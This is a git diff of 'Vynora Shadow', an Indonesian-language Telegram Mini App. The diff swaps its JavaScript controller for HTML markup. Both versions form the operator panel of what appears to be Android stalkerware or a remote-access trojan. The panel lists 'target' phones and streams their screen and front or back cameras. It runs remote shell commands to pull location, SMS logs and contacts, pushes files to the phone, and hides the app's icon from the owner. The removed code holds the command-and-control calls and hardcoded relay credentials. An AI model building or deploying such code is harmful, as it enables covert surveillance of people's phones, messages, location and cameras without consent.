@@ -1,534 +1,356 @@
-const API_BASE = "https://vynora-shadow.vercel.app";
-const tg = window.Telegram.WebApp;
-tg.expand();
-tg.ready();
-tg.setHeaderColor('#0b1120');
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Vynora Shadow</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Material+Symbols+Rounded:opsz,wght,FILL,GRAD@24,400,1,0" />
+    <link rel="stylesheet" href="/miniapp/style.css">
+</head>
+<body>
+    <!-- HEADER -->
+    <header class="app-header">
+        <div class="header-left">
+            <div class="logo">V</div>
+            <div class="header-title">
+                <h1>Vynora Shadow <span class="badge-pro">PRO</span></h1>
+            </div>
+        </div>
+        <button class="icon-btn" id="btn-refresh" title="Refresh">
+            <span class="material-symbols-rounded">sync</span>
+        </button>
+    </header>
 
-let peerConnection = null;
-let currentDeviceId = null;
-let icePollTimer = null;
-let iceSlowdownTimer = null;
-let watchdogTimer = null;
-let currentDevices = [];
-let currentSource = 'screen';
-let switching = false;
-
-function getHeaders() {
-    return { 'Content-Type': 'application/json', 'X-Telegram-Init-Data': tg.initData };
-}
-
-function toast(msg, type = 'info') {
-    const el = document.getElementById('toast');
-    if (!el) return;
-    el.textContent = msg;
-    el.style.color = type === 'error' ? '#ef4444' : (type === 'success' ? '#10b981' : '#f8fafc');
-    el.classList.add('show');
-    clearTimeout(el._t);
-    el._t = setTimeout(() => el.classList.remove('show'), 2600);
-    try { tg.HapticFeedback.impactOccurred(type === 'error' ? 'rigid' : 'light'); } catch (e) {}
-}
-
-function escapeHtml(s) {
-    return String(s || '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
-}
-
-// ==========================================
-// 1. NAVIGATION & UI
-// ==========================================
-document.querySelectorAll('.nav-item').forEach(btn => {
-    btn.onclick = () => {
-        document.querySelectorAll('.nav-item').forEach(b => b.classList.remove('active'));
-        document.querySelectorAll('.tab-panel').forEach(p => p.classList.remove('active'));
-        btn.classList.add('active');
-        document.getElementById('tab-' + btn.dataset.tab).classList.add('active');
-        try { tg.HapticFeedback.selectionChanged(); } catch (e) {}
-    };
-});
-
-document.querySelector('.close-sheet').onclick = () => {
-    document.getElementById('detail-sheet').classList.add('hidden');
-};
-
-// ==========================================
-// 2. DEVICES LOADING & RENDERING
-// ==========================================
-function renderSkeleton() {
-    const list = document.getElementById('device-list');
-    list.innerHTML = '';
-    for (let i = 0; i < 2; i++) {
-        const sk = document.createElement('div');
-        sk.className = 'device-card';
-        sk.innerHTML = `
-            <div class="skeleton" style="width:48px;height:48px;border-radius:14px;flex-shrink:0;background:rgba(255,255,255,0.05);"></div>
-            <div style="flex:1;">
-                <div class="skeleton" style="height:16px;width:60%;margin-bottom:8px;background:rgba(255,255,255,0.05);"></div>
-                <div class="skeleton" style="height:12px;width:40%;background:rgba(255,255,255,0.05);"></div>
-            </div>`;
-        list.appendChild(sk);
-    }
-}
-
-async function loadDevices(showLoading = true) {
-    if (showLoading) renderSkeleton();
-    try {
-        const res = await fetch(`${API_BASE}/api/devices`, { headers: getHeaders() });
-        if (!res.ok) throw new Error("Gagal memuat perangkat");
-        const data = await res.json();
-        currentDevices = data.devices || [];
-
-        const online = currentDevices.filter(d => d.status === 'online').length;
-        document.getElementById('stat-total').textContent = currentDevices.length;
-        document.getElementById('stat-online').textContent = online;
-        document.getElementById('stat-offline').textContent = currentDevices.length - online;
-        document.getElementById('badge-device-count').textContent = currentDevices.length;
-        
-        document.getElementById('subtitle').textContent = currentDevices.length === 0
-            ? 'Belum ada perangkat target'
-            : `${online} perangkat target aktif`;
-            
-        document.getElementById('last-update').textContent =
-            'Diperbarui ' + new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' });
-
-        const listEl = document.getElementById('device-list');
-        listEl.innerHTML = '';
-
-        if (currentDevices.length === 0) {
-            listEl.innerHTML = `<div class="empty-state" style="text-align:center; padding: 40px 0; color: var(--text-muted);">
-                <span class="material-symbols-rounded" style="font-size:48px; opacity:0.5;">devices_other</span>
-                <p>Belum ada perangkat target yang ditautkan.</p>
-            </div>`;
-            return;
-        }
-
-        currentDevices.forEach(device => {
-            const isOnline = device.status === 'online';
-            const card = document.createElement('div');
-            card.className = 'device-card';
-            card.innerHTML = `
-                <div class="device-avatar">${(device.device_name || '?').charAt(0).toUpperCase()}</div>
-                <div class="device-info">
-                    <h3>${escapeHtml(device.device_name)}</h3>
-                    <div class="device-meta">
-                        <span class="status-dot ${device.status}"></span>
-                        <span style="color: ${isOnline ? 'var(--success)' : 'var(--danger)'}">${isOnline ? 'Online' : 'Offline'}</span>
-                        ${isOnline ? '• 24ms' : ''}
+    <!-- MAIN CONTENT -->
+    <main class="app-content">
+        <!-- TAB: DEVICES -->
+        <section class="tab-panel active" id="tab-devices">
+            <div class="workspace-card">
+                <div class="ws-left">
+                    <div class="logo-large">
+                        V
+                        <div class="status-indicator online"></div>
                     </div>
-                    ${isOnline ? `
-                    <div class="device-tags">
-                        <span class="tag"><span class="material-symbols-rounded" style="font-size:14px;">battery_full</span> 84%</span>
-                        <span class="tag"><span class="material-symbols-rounded" style="font-size:14px;">wifi</span> 6</span>
+                    <div class="ws-info">
+                        <h2>Vynora <span class="material-symbols-rounded shield-icon">verified_user</span></h2>
+                        <p id="subtitle">Memuat data...</p>
                     </div>
-                    ` : ''}
                 </div>
-                <div class="card-actions">
-                    <button class="btn-icon primary" data-action="view" title="Lihat" ${!isOnline ? 'disabled style="opacity:0.4"' : ''}>
-                        <span class="material-symbols-rounded">play_arrow</span>
-                    </button>
-                    <button class="btn-icon danger"  data-action="delete" title="Hapus">
-                        <span class="material-symbols-rounded">delete</span>
-                    </button>
-                </div>`;
+                <button class="icon-btn circle" id="btn-refresh-2">
+                    <span class="material-symbols-rounded">sync</span>
+                </button>
+            </div>
 
-            card.onclick = (e) => {
-                if(e.target.closest('[data-action="delete"]')) return;
-                if(!isOnline) { toast('Perangkat target sedang offline.', 'error'); return; }
-                
-                document.getElementById('detail-name').textContent = device.device_name;
-                currentDeviceId = device.device_id;
-                currentSource = device.source || 'screen';
-                
-                document.getElementById('detail-sheet').classList.remove('hidden');
-                try { tg.HapticFeedback.impactOccurred('light'); } catch(e){}
-            };
+            <div class="summary-cards">
+                <div class="summary-card">
+                    <span class="material-symbols-rounded sc-icon total">smartphone</span>
+                    <span class="summary-num" id="stat-total">0</span>
+                    <span class="summary-label">Perangkat</span>
+                </div>
+                <div class="summary-card">
+                    <span class="material-symbols-rounded sc-icon online">sensors</span>
+                    <span class="summary-num online" id="stat-online">0</span>
+                    <span class="summary-label">Online</span>
+                </div>
+                <div class="summary-card">
+                    <span class="material-symbols-rounded sc-icon offline">wifi_off</span>
+                    <span class="summary-num offline" id="stat-offline">0</span>
+                    <span class="summary-label">Offline</span>
+                </div>
+            </div>
 
-            card.querySelector('[data-action="delete"]').onclick = (e) => { 
-                e.stopPropagation(); 
-                if(confirm('Hapus perangkat target ini?')) {
-                    fetch(`${API_BASE}/api/devices/delete`, {
-                        method: 'POST', headers: getHeaders(), body: JSON.stringify({ device_id: device.device_id })
-                    }).then(res => {
-                        if(res.ok) { toast('Perangkat dihapus', 'success'); loadDevices(); }
-                        else toast('Gagal menghapus', 'error');
-                    });
-                }
-            };
+            <div class="section-title">
+                <div class="title-left">
+                    <h2>Daftar Perangkat</h2>
+                    <span class="badge-count" id="badge-device-count">0</span>
+                </div>
+                <span class="muted" id="last-update"></span>
+            </div>
+
+            <div id="device-list" class="device-grid"></div>
             
-            listEl.appendChild(card);
-        });
-    } catch (err) {
-        toast(err.message, 'error');
-    }
-}
+            <button class="btn-outline-dashed" id="btn-pair-new">
+                <span class="material-symbols-rounded">add</span> Tautkan Perangkat Baru
+            </button>
+        </section>
 
-// ==========================================
-// 3. FITUR MODAL & C2 (ADB SHELL / FILE)
-// ==========================================
-document.getElementById('btn-adb-shell').onclick = () => {
-    document.getElementById('detail-sheet').classList.add('hidden');
-    document.getElementById('terminal-modal').classList.remove('hidden');
-    document.getElementById('terminal-output').innerHTML = '<div class="term-line">Vynora Shell v1.0 (Ketik perintah di bawah)</div>';
-    document.getElementById('term-input').focus();
-};
+        <!-- TAB: ACTIVITY -->
+        <section class="tab-panel" id="tab-activity">
+            <div class="section-title" style="margin-top: 10px;">
+                <div class="title-left">
+                    <h2>Log Aktivitas</h2>
+                </div>
+                <button class="btn-text-small" onclick="toast('Log dibersihkan', 'success')">Bersihkan</button>
+            </div>
+            <p class="muted" style="margin-top:-10px; margin-bottom: 20px;">Riwayat telemetri & sesi kendali jarak jauh</p>
 
-document.getElementById('btn-close-terminal').onclick = () => {
-    document.getElementById('terminal-modal').classList.add('hidden');
-};
+            <div class="filter-pills">
+                <button class="pill active">Semua</button>
+                <button class="pill">Sesi Remote</button>
+                <button class="pill">Koneksi</button>
+            </div>
 
-window.handleTerminalEnter = (e) => {
-    if (e.key === 'Enter') executeTerminal();
-};
+            <div class="activity-list">
+                <div class="activity-item">
+                    <div class="act-icon success"><span class="material-symbols-rounded">wifi</span></div>
+                    <div class="act-info">
+                        <h4>Koneksi Berhasil</h4>
+                        <p>Koneksi aman via Wi-Fi 6 • Latensi 24ms</p>
+                    </div>
+                    <span class="act-time">Baru saja</span>
+                </div>
+                <div class="activity-item">
+                    <div class="act-icon primary"><span class="material-symbols-rounded">monitor_heart</span></div>
+                    <div class="act-info">
+                        <h4>Sinkronisasi Workspace</h4>
+                        <p>Status perangkat diperbarui otomatis</p>
+                    </div>
+                    <span class="act-time">19.05</span>
+                </div>
+            </div>
+        </section>
 
-document.getElementById('btn-send-cmd').onclick = executeTerminal;
+        <!-- TAB: SETTINGS -->
+        <section class="tab-panel" id="tab-settings">
+            <div class="section-title" style="margin-top: 10px;">
+                <div class="title-left">
+                    <h2>Setelan Workspace</h2>
+                </div>
+            </div>
+            <p class="muted" style="margin-top:-10px; margin-bottom: 20px;">Konfigurasi keamanan & preferensi Vynora Shadow</p>
 
-window.runShellCmd = (cmd) => {
-    document.getElementById('term-input').value = cmd;
-    executeTerminal();
-};
+            <div class="settings-group">
+                <div class="settings-item">
+                    <div class="si-left">
+                        <span class="material-symbols-rounded si-icon blue">lock</span>
+                        <div>
+                            <h4>Enkripsi End-to-End</h4>
+                            <p>AES-256 Tunnel aktif</p>
+                        </div>
+                    </div>
+                    <span class="badge-status">AKTIF</span>
+                </div>
+                <div class="settings-item">
+                    <div class="si-left">
+                        <span class="material-symbols-rounded si-icon green">notifications_active</span>
+                        <div>
+                            <h4>Notifikasi Status</h4>
+                            <p>Peringatan saat perangkat offline</p>
+                        </div>
+                    </div>
+                    <div class="toggle active"></div>
+                </div>
+                <div class="settings-item">
+                    <div class="si-left">
+                        <span class="material-symbols-rounded si-icon purple">fingerprint</span>
+                        <div>
+                            <h4>Kunci Biometrik</h4>
+                            <p>Wajibkan sidik jari sebelum kontrol</p>
+                        </div>
+                    </div>
+                    <div class="toggle active"></div>
+                </div>
+            </div>
 
-async function executeTerminal() {
-    const input = document.getElementById('term-input');
-    const btnSend = document.getElementById('btn-send-cmd');
-    const cmd = input.value.trim();
-    if (!cmd) return;
+            <div class="settings-group" style="margin-top: 20px;">
+                <div class="settings-item plain">
+                    <span>Relay Server</span>
+                    <span class="muted">ap-southeast-1 (Jakarta)</span>
+                </div>
+                <div class="settings-item plain">
+                    <span>Versi Aplikasi</span>
+                    <span class="muted" style="color: var(--primary);">v2.4.0-shadow</span>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <!-- BOTTOM NAVIGATION -->
+    <nav class="bottom-nav" id="bottom-nav">
+        <button class="nav-item active" data-tab="devices">
+            <span class="material-symbols-rounded">smartphone</span><span>Perangkat</span>
+        </button>
+        <button class="nav-item" data-tab="activity">
+            <span class="material-symbols-rounded">receipt_long</span><span>Aktivitas</span>
+        </button>
+        <button class="nav-item" data-tab="settings">
+            <span class="material-symbols-rounded">settings</span><span>Setelan</span>
+        </button>
+    </nav>
+
+    <!-- MODALS & BOTTOM SHEETS -->
     
-    // KUNCI PERBAIKAN: Matikan input & tombol saat loading agar tidak spam
-    input.disabled = true;
-    btnSend.disabled = true;
+    <!-- 1. Device Details Bottom Sheet -->
+    <div id="detail-sheet" class="sheet-backdrop hidden">
+        <div class="sheet-content detail-sheet">
+            <div class="drag-handle"></div>
+            
+            <div class="detail-header" style="margin-bottom: 24px;">
+                <div class="device-avatar large">A</div>
+                <div class="detail-title">
+                    <h2 id="detail-name">Android Device</h2>
+                    <div class="detail-meta">
+                        <span class="badge-connected">TERHUBUNG</span>
+                    </div>
+                    <p class="detail-sub" id="detail-sub">Wi-Fi 6 • 24ms • 84% Bat</p>
+                </div>
+                <button class="icon-btn circle close-sheet">
+                    <span class="material-symbols-rounded">close</span>
+                </button>
+            </div>
 
-    const out = document.getElementById('terminal-output');
-    out.innerHTML += `<div class="term-line"><span class="term-prompt">$</span> ${escapeHtml(cmd)}</div>`;
-    out.innerHTML += `<div class="term-line term-muted" id="loading-cmd">Mengeksekusi...</div>`;
-    out.scrollTop = out.scrollHeight;
-    input.value = '';
+            <!-- Action Grid -->
+            <div class="action-grid">
+                <button class="action-btn primary" id="btn-kontrol-layar">
+                    <span class="material-symbols-rounded">devices</span> Kontrol Layar
+                </button>
+                <button class="action-btn secondary" id="btn-transfer-file">
+                    <span class="material-symbols-rounded">folder_open</span> Transfer File
+                </button>
+                <button class="action-btn secondary" id="btn-adb-shell">
+                    <span class="material-symbols-rounded">terminal</span> ADB Shell
+                </button>
+                <button class="action-btn danger" onclick="openHideWarning()">
+                    <span class="material-symbols-rounded">visibility_off</span> Sembunyikan APK
+                </button>
+            </div>
+        </div>
+    </div>
 
-    try {
-        await fetch(`${API_BASE}/api/terminal/send`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                device_id: currentDeviceId,
-                action: "shell",
-                payload: { command: cmd }
-            })
-        });
+    <!-- 2. Terminal Modal (ADB Shell - Dashboard) -->
+    <div id="terminal-modal" class="sheet-backdrop hidden" style="z-index: 600;">
+        <div class="sheet-content" style="height: 85vh; display: flex; flex-direction: column;">
+            <div class="detail-header" style="margin-bottom: 10px;">
+                <div class="detail-title">
+                    <h2>ADB Shell</h2>
+                    <p class="muted" style="margin: 0;">Eksekusi perintah jarak jauh di HP target</p>
+                </div>
+                <button class="icon-btn circle" id="btn-close-terminal">
+                    <span class="material-symbols-rounded">close</span>
+                </button>
+            </div>
+            
+            <div class="filter-pills" style="margin-bottom: 10px; flex-wrap: wrap;">
+                <button class="pill" onclick="runShellCmd('help')" style="background: var(--primary); color: white;">Bantuan (Help)</button>
+                <button class="pill" onclick="runShellCmd('get_battery')">Baterai Target</button>
+                <button class="pill" onclick="runShellCmd('get_location')">Lokasi Target</button>
+                <button class="pill" onclick="runShellCmd('get_sms')">Log SMS</button>
+                <button class="pill" onclick="runShellCmd('get_contacts')">Kontak</button>
+                <button class="pill" onclick="runShellCmd('open com.whatsapp')">WhatsApp</button>
+                <button class="pill" onclick="runShellCmd('show_app')">Munculkan APK</button>
+            </div>
 
-        const res = await fetch(`${API_BASE}/api/terminal/result/${currentDeviceId}?timeout=10`);
-        const data = await res.json();
+            <div class="terminal-window" id="terminal-output">
+                <div class="term-line">Vynora Shell v1.0 (Ketik perintah di bawah)</div>
+            </div>
+
+            <div class="terminal-input-row">
+                <span class="term-prompt">$</span>
+                <input type="text" id="term-input" placeholder="Ketik perintah..." autocomplete="off" onkeypress="handleTerminalEnter(event)">
+                <button class="btn-icon primary" id="btn-send-cmd">
+                    <span class="material-symbols-rounded">send</span>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- 3. Transfer File Modal -->
+    <div id="transfer-modal" class="sheet-backdrop hidden" style="z-index: 600;">
+        <div class="sheet-content">
+            <div class="detail-header">
+                <div class="detail-title">
+                    <h2>Transfer File</h2>
+                    <p class="muted" style="margin: 0;">File akan disimpan di /Download/Vynora/ HP target</p>
+                </div>
+            </div>
+            <input type="file" id="file-input" style="display:none" onchange="handleFileUpload(event)">
+            <button class="action-btn primary" style="width: 100%; padding: 20px; margin-bottom: 10px;" id="btn-pick-file">
+                <span class="material-symbols-rounded">upload_file</span> Pilih File
+            </button>
+            <button class="action-btn secondary" style="width: 100%;" id="btn-cancel-transfer">
+                Batal
+            </button>
+        </div>
+    </div>
+
+    <!-- 4. Fullscreen WebRTC Viewer -->
+    <div id="viewer-view" class="viewer hidden">
+        <div class="viewer-header">
+            <button class="icon-btn light" id="btn-back">
+                <span class="material-symbols-rounded">arrow_back</span>
+            </button>
+            <span id="viewer-title">Live Viewer</span>
+            <button class="icon-btn light" id="btn-stop">
+                <span class="material-symbols-rounded">close</span>
+            </button>
+        </div>
         
-        if(document.getElementById('loading-cmd')) document.getElementById('loading-cmd').remove();
+        <div class="video-container" id="video-container">
+            <video id="remote-video" autoplay playsinline></video>
+            <div id="video-loader" class="overlay">
+                <div class="spinner"></div>
+                <span>Menghubungkan...</span>
+            </div>
+        </div>
+
+        <!-- FLOATING ADB SHELL (BARU) -->
+        <button id="btn-floating-adb" class="fab-adb">
+            <span class="material-symbols-rounded">terminal</span>
+        </button>
+
+        <!-- FLOATING TERMINAL BOX (BARU) -->
+        <div id="floating-term" class="floating-term hidden">
+            <div class="ft-header" id="ft-drag-handle">
+                <span>ADB Shell (Floating)</span>
+                <button id="btn-close-ft"><span class="material-symbols-rounded" style="font-size:18px;">close</span></button>
+            </div>
+            <div class="ft-output" id="ft-output">
+                <div class="term-line">Vynora Shell siap...</div>
+            </div>
+            <div class="ft-input-row">
+                <span class="term-prompt">$</span>
+                <input type="text" id="ft-input" placeholder="Ketik perintah..." autocomplete="off">
+                <button id="btn-ft-send"><span class="material-symbols-rounded" style="font-size:18px;">send</span></button>
+            </div>
+        </div>
         
-        if (data.status === 'success') {
-            let cleanOutput = data.output.replace(/^Error:\s*/, '');
-            if (!cleanOutput || cleanOutput.trim() === "") {
-                cleanOutput = "Perintah dieksekusi, tetapi tidak ada data yang ditemukan.";
-            }
-            out.innerHTML += `<div class="term-line">${escapeHtml(cleanOutput).replace(/\n/g, '<br>')}</div>`;
-        } else {
-            let errorMsg = data.output;
-            if (!errorMsg.startsWith("Error") && !errorMsg.startsWith("Gagal")) {
-                errorMsg = "Error: " + errorMsg;
-            }
-            out.innerHTML += `<div class="term-line term-error">${escapeHtml(errorMsg).replace(/\n/g, '<br>')}</div>`;
-        }
-    } catch (e) {
-        if(document.getElementById('loading-cmd')) document.getElementById('loading-cmd').remove();
-        out.innerHTML += `<div class="term-line term-error">Gagal terhubung ke server.</div>`;
-    } finally {
-        // Buka kembali kuncian input
-        input.disabled = false;
-        btnSend.disabled = false;
-        input.focus();
-        out.scrollTop = out.scrollHeight;
-    }
-}
+        <div class="viewer-controls" id="viewer-controls">
+            <button class="source-btn active" data-source="screen">
+                <span class="material-symbols-rounded">desktop_windows</span><span>Layar</span>
+            </button>
+            <button class="source-btn" data-source="camera_front">
+                <span class="material-symbols-rounded">photo_camera_front</span><span>Depan</span>
+            </button>
+            <button class="source-btn" data-source="camera_back">
+                <span class="material-symbols-rounded">photo_camera_back</span><span>Belakang</span>
+            </button>
+        </div>
+    </div>
 
-// --- HIDE APK WARNING MODAL ---
-window.openHideWarning = function() {
-    document.getElementById('detail-sheet').classList.add('hidden');
-    document.getElementById('hide-warning-modal').classList.remove('hidden');
-};
+    <!-- 5. Hide APK Warning Modal -->
+    <div id="hide-warning-modal" class="sheet-backdrop hidden" style="z-index: 700;">
+        <div class="sheet-content" style="text-align: center; padding-top: 30px; padding-bottom: 30px;">
+            <div style="background: rgba(239, 68, 68, 0.15); width: 64px; height: 64px; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 16px;">
+                <span class="material-symbols-rounded" style="font-size: 32px; color: var(--danger);">warning</span>
+            </div>
+            <h2 style="margin-bottom: 8px; font-size: 20px;">Peringatan Sistem</h2>
+            <p class="muted" style="margin-bottom: 24px; line-height: 1.6; padding: 0 10px;">
+                Fitur ini bekerja optimal pada <b>Android 10 ke bawah</b>.<br><br>
+                Pada perangkat Android 11+, peluncur sistem mungkin memblokir penyembunyian ikon. Jika ikon tidak hilang atau malah membuka Setelan, Anda dapat memunculkannya kembali dengan mengetik <code>show_app</code> di Terminal.
+            </p>
+            <div style="display: flex; gap: 12px;">
+                <button class="action-btn secondary" style="flex: 1; padding: 16px;" onclick="closeHideWarning()">Batal</button>
+                <button class="action-btn danger" style="flex: 1; padding: 16px;" onclick="confirmHideApp()">Ya, Sembunyikan</button>
+            </div>
+        </div>
+    </div>
 
-window.closeHideWarning = function() {
-    document.getElementById('hide-warning-modal').classList.add('hidden');
-};
+    <!-- Toast Notification -->
+    <div id="toast" class="toast"></div>
 
-window.confirmHideApp = function() {
-    closeHideWarning();
-    document.getElementById('detail-sheet').classList.add('hidden'); // pastikan tertutup
-    document.getElementById('terminal-modal').classList.remove('hidden'); // buka terminal untuk lihat respon
-    
-    document.getElementById('terminal-output').innerHTML = '<div class="term-line">Vynora Shell v1.0 (Ketik perintah di bawah)</div>';
-    runShellCmd('hide_app');
-};
-
-// --- FITUR TRANSFER FILE ---
-document.getElementById('btn-transfer-file').onclick = () => {
-    document.getElementById('detail-sheet').classList.add('hidden');
-    document.getElementById('transfer-modal').classList.remove('hidden');
-};
-
-document.getElementById('btn-cancel-transfer').onclick = () => {
-    document.getElementById('transfer-modal').classList.add('hidden');
-};
-
-document.getElementById('btn-pick-file').onclick = () => {
-    document.getElementById('file-input').click();
-};
-
-window.handleFileUpload = function(event) {
-    const file = event.target.files[0];
-    if (!file) return;
-
-    toast('Membaca file...', 'info');
-    const reader = new FileReader();
-    
-    reader.onload = async function() {
-        const base64Data = reader.result.split(',')[1];
-        
-        toast('Mengirim file ke HP target...', 'info');
-        document.getElementById('transfer-modal').classList.add('hidden');
-        
-        try {
-            await fetch(`${API_BASE}/api/terminal/send`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    device_id: currentDeviceId,
-                    action: "transfer_file",
-                    payload: { filename: file.name, data: base64Data }
-                })
-            });
-            toast('File berhasil dikirim ke antrean HP target!', 'success');
-        } catch(e) {
-            toast('Gagal mengirim file', 'error');
-        }
-    };
-    reader.readAsDataURL(file);
-};
-
-// ==========================================
-// 4. WEBRTC VIEWER LOGIC (KONTROL LAYAR)
-// ==========================================
-document.getElementById('btn-kontrol-layar').onclick = () => {
-    document.getElementById('detail-sheet').classList.add('hidden');
-    const device = currentDevices.find(d => d.device_id === currentDeviceId);
-    startViewing(currentDeviceId, device ? device.device_name : 'Device', false, currentSource);
-};
-
-function setActiveSourceButton(source) {
-    document.querySelectorAll('.source-btn').forEach(b => {
-        b.classList.toggle('active', b.dataset.source === source);
-    });
-}
-
-async function startViewing(deviceId, name, skipReset = false, initialSource = 'screen') {
-    stopViewing(true);
-    currentDeviceId = deviceId;
-    currentSource = initialSource || 'screen';
-    setActiveSourceButton(currentSource);
-
-    document.getElementById('viewer-title').textContent = name || 'Live Viewer';
-    document.getElementById('viewer-view').classList.remove('hidden');
-    document.getElementById('bottom-nav').classList.add('hidden');
-
-    const loader = document.getElementById('video-loader');
-    loader.style.display = 'flex';
-    const loaderText = loader.querySelector('span');
-    loaderText.textContent = skipReset ? 'Menghubungkan...' : 'Menyiapkan sesi...';
-
-    const videoEl = document.getElementById('remote-video');
-    videoEl.srcObject = null;
-
-    let videoTrackReceived = false;
-    const thisSession = { closed: false };
-
-    watchdogTimer = setTimeout(() => {
-        if (!videoTrackReceived && peerConnection && !thisSession.closed) {
-            toast('Koneksi lambat. Coba matikan Wi-Fi/Data sejenak.', 'error');
-            stopViewing();
-        }
-        watchdogTimer = null;
-    }, 10000);
-
-    try {
-        if (!skipReset) {
-            await fetch(`${API_BASE}/api/signaling/reset/${deviceId}`, { method: 'POST' });
-        }
-
-        let offerData = null;
-        for (let attempt = 0; attempt < 3; attempt++) {
-            loaderText.textContent = attempt === 0 ? 'Menghubungkan...' : `Menghubungkan (${attempt + 1}/3)...`;
-            try {
-                const offerRes = await fetch(`${API_BASE}/api/signaling/offer?device_id=${deviceId}&timeout=8`);
-                if (offerRes.ok) {
-                    offerData = await offerRes.json();
-                    break;
-                }
-            } catch (e) { }
-        }
-
-        if (!offerData) throw new Error("HP target tidak merespons.");
-
-        loaderText.textContent = 'Menerima video...';
-
-        peerConnection = new RTCPeerConnection({
-            iceServers: [
-                { urls: "stun:stun.l.google.com:19302" },
-                { urls: "stun:stun1.l.google.com:19302" },
-                { urls: "stun:stun2.l.google.com:19302" },
-                { urls: "stun:stun3.l.google.com:19302" },
-                { urls: "stun:stun4.l.google.com:19302" },
-                { urls: "turn:global.relay.metered.ca:80", username: "49e044d156579e73db8bc010", credential: "n6/eFZoSEq6DWzEV" },
-                { urls: "turn:global.relay.metered.ca:443", username: "49e044d156579e73db8bc010", credential: "n6/eFZoSEq6DWzEV" }
-            ],
-            rtcpMuxPolicy: "require", bundlePolicy: "max-bundle"
-        });
-
-        peerConnection.ontrack = (event) => {
-            if (videoEl.srcObject !== event.streams[0]) {
-                videoTrackReceived = true;
-                if (watchdogTimer) { clearTimeout(watchdogTimer); watchdogTimer = null; }
-                videoEl.srcObject = event.streams[0];
-                videoEl.muted = true;
-                videoEl.play().catch(e => console.log("Autoplay:", e)).finally(() => {
-                    loader.style.display = 'none';
-                });
-                const track = event.streams[0].getVideoTracks()[0];
-                if (track) {
-                    const s = track.getSettings();
-                    const c = document.getElementById('video-container');
-                    c.classList.remove('portrait', 'landscape');
-                    c.classList.add((s.width || 0) >= (s.height || 0) ? 'landscape' : 'portrait');
-                }
-            }
-        };
-
-        peerConnection.onicecandidate = (event) => {
-            if (event.candidate) {
-                fetch(`${API_BASE}/api/signaling/ice`, {
-                    method: 'POST', headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ device_id: deviceId, candidate: event.candidate, role: 'parent' })
-                });
-            }
-        };
-
-        peerConnection.oniceconnectionstatechange = () => {
-            if (!videoTrackReceived && loader.style.display !== 'none') {
-                loaderText.textContent = `Status: ${peerConnection?.iceConnectionState}...`;
-            }
-            if (peerConnection?.iceConnectionState === 'failed') {
-                if (watchdogTimer) { clearTimeout(watchdogTimer); watchdogTimer = null; }
-                loader.style.display = 'none';
-                toast('Koneksi P2P gagal. Jaringan memblokir TURN.', 'error');
-                stopViewing();
-            }
-        };
-
-        await peerConnection.setRemoteDescription(new RTCSessionDescription({ type: 'offer', sdp: offerData.sdp }));
-        const answer = await peerConnection.createAnswer();
-        await peerConnection.setLocalDescription(answer);
-
-        const ansRes = await fetch(`${API_BASE}/api/signaling/answer`, {
-            method: 'POST', headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ device_id: deviceId, sdp: answer.sdp })
-        });
-        if (!ansRes.ok) throw new Error("Gagal mengirim jawaban");
-
-        startIcePolling(deviceId);
-    } catch (err) {
-        thisSession.closed = true;
-        if (watchdogTimer) { clearTimeout(watchdogTimer); watchdogTimer = null; }
-        toast(err.message, 'error');
-        stopViewing();
-    }
-}
-
-function startIcePolling(deviceId) {
-    if (icePollTimer) { clearTimeout(icePollTimer); icePollTimer = null; }
-    if (iceSlowdownTimer) { clearTimeout(iceSlowdownTimer); iceSlowdownTimer = null; }
-
-    let fast = true;
-    const pollLoop = async () => {
-        if (!peerConnection || peerConnection.connectionState === "closed") return;
-        try {
-            const res = await fetch(`${API_BASE}/api/signaling/ice/${deviceId}?role=parent&timeout=2`);
-            if (res.ok) {
-                const data = await res.json();
-                if (peerConnection && peerConnection.connectionState !== "closed") {
-                    data.candidates.forEach(c =>
-                        peerConnection.addIceCandidate(new RTCIceCandidate(c)).catch(() => {})
-                    );
-                }
-            }
-        } catch { }
-        if (peerConnection && peerConnection.connectionState !== "closed") {
-            icePollTimer = setTimeout(pollLoop, fast ? 200 : 2000);
-        }
-    };
-    icePollTimer = setTimeout(pollLoop, 200);
-    iceSlowdownTimer = setTimeout(() => { fast = false; iceSlowdownTimer = null; }, 15000);
-}
-
-function stopViewing(silent = false) {
-    if (icePollTimer) { clearTimeout(icePollTimer); icePollTimer = null; }
-    if (iceSlowdownTimer) { clearTimeout(iceSlowdownTimer); iceSlowdownTimer = null; }
-    if (watchdogTimer) { clearTimeout(watchdogTimer); watchdogTimer = null; }
-    if (peerConnection) { peerConnection.close(); peerConnection = null; }
-    const videoEl = document.getElementById('remote-video');
-    if (videoEl) { videoEl.pause(); videoEl.srcObject = null; }
-    document.getElementById('viewer-view').classList.add('hidden');
-    document.getElementById('bottom-nav').classList.remove('hidden');
-    if (!silent) loadDevices(false);
-}
-
-async function switchSource(mode) {
-    if (!currentDeviceId || switching) return;
-    if (mode === currentSource) return;
-
-    const devId = currentDeviceId;
-    const name = document.getElementById('viewer-title').textContent;
-    const label = mode === 'screen' ? 'Layar' : mode === 'camera_front' ? 'Kamera Depan' : 'Kamera Belakang';
-    const previousSource = currentSource;
-
-    switching = true;
-    document.querySelectorAll('.source-btn').forEach(b => b.disabled = true);
-    try {
-        setActiveSourceButton(mode);
-        currentSource = mode;
-        const loader = document.getElementById('video-loader');
-        loader.style.display = 'flex';
-        loader.querySelector('span').textContent = `Beralih ke ${label}...`;
-
-        await fetch(`${API_BASE}/api/signaling/command/${devId}`, {
